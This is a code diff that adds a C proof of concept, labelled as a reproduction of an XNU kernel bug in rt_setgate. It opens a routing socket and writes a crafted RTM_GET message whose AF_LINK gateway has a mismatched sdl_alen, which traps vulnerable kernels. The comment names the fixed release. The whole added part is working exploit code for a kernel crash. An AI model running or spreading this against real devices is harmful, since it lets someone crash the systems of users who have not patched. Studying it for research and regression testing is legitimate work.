@@ -1898,3 +1898,79 @@ int apfsuc_run(uint16_t reason, char *out, size_t outlen)
     IOObjectRelease(svc);
     return 0;
 }
+
+// --- XNU rt_setgate AF_LINK gateway repro ----------------------------------
+// Old rt_setgate copied a user sockaddr_dl into rt_gateway without looking at
+// sdl_nlen/sdl_alen, and the link-address copier asserted sdl_alen == the copy
+// size (brk #0x5519). A sockaddr_dl whose sdl_alen disagrees with the 32-byte
+// aligned copy length traps the vulnerable kernel; 27.2.1 relaxed it to
+// `size <= sdl_alen` and added the gateway validation.
+#include <net/if_dl.h>
+/* iOS SDK ships no net/route.h: declare the pieces of rt_msghdr we need.
+   Field order matches the BSD header (pid before seq). */
+#define RTM_VERSION 5
+#define RTM_GET 0x4
+#define RTA_DST 0x1
+#define RTA_GATEWAY 0x2
+#ifndef AF_ROUTE
+#define AF_ROUTE 17
+#endif
+struct rtgw_msghdr {
+    unsigned short rtm_msglen, rtm_version, rtm_type, rtm_index;
+    int rtm_flags, rtm_addrs;
+    int rtm_pid, rtm_seq, rtm_errno, rtm_use;
+    unsigned int rtm_inits;
+    unsigned int rtm_rmx[32];
+};
+#include <netinet/in.h>
+#include <sys/socket.h>
+
+int rtgw_run(int alen, int nlen, int mtype, int addrs, int socktype, char *out, size_t outlen)
+{
+    int fd = socket(AF_ROUTE, socktype ? socktype : SOCK_RAW, 0);
+    if (fd < 0) {
+        snprintf(out, outlen, "socket(type=%d) failed errno=%d (%s)\n", socktype, errno, strerror(errno));
+        return -1;
+    }
+
+    struct sockaddr sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_family = AF_ROUTE;
+    sa.sa_len = sizeof(sa);
+    int brc = bind(fd, &sa, sizeof(sa));
+    int berr = errno;
+
+    unsigned char msg[256];
+    memset(msg, 0, sizeof(msg));
+    struct rtgw_msghdr *h = (struct rtgw_msghdr *)msg;
+    h->rtm_version = RTM_VERSION;
+    h->rtm_type = (unsigned short)(mtype ? mtype : RTM_GET);
+    h->rtm_seq = (unsigned short)getpid();
+    h->rtm_pid = getpid();
+    h->rtm_addrs = (short)(addrs >= 0 ? addrs : (RTA_DST | RTA_GATEWAY));
+
+    unsigned char *p = msg + sizeof(*h);
+    struct sockaddr_in *dst = (struct sockaddr_in *)p;
+    dst->sin_len = sizeof(*dst);
+    dst->sin_family = AF_INET;
+    dst->sin_addr.s_addr = htonl(0x7f000001);
+    p += sizeof(*dst);
+
+    struct sockaddr_dl *sdl = (struct sockaddr_dl *)p;
+    sdl->sdl_len = 20;
+    sdl->sdl_family = AF_LINK;
+    sdl->sdl_type = 6;
+    sdl->sdl_nlen = (unsigned char)nlen;
+    sdl->sdl_alen = (unsigned char)alen;
+    p += 20;
+    h->rtm_msglen = (unsigned short)(p - msg);
+
+    errno = 0;
+    ssize_t w = write(fd, msg, h->rtm_msglen);
+    int werr = errno;
+    snprintf(out, outlen,
+             "fd=%d bind=%d/%d type=%d alen=%d msglen=%u write=%zd errno=%d (%s)\n",
+             fd, brc, berr, socktype, alen, h->rtm_msglen, w, werr, strerror(werr));
+    close(fd);
+    return (int)w;
+}
